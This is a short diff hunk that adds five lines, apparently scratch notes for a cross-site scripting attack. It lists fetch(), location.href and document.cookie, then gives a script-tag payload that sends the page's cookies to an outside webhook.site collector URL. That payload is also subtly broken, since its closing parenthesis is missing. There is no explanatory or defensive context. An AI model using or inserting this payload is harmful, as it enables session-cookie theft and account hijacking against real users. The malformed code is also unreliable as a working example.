@@ -1,0 +1,5 @@
+fetch()
+location.href = ""
+document.cookie
+
+<script>fetch("https://webhook.site/f707183d-818a-4d6e-bd9c-8c5c2717c2a6" + document.cookie</script>
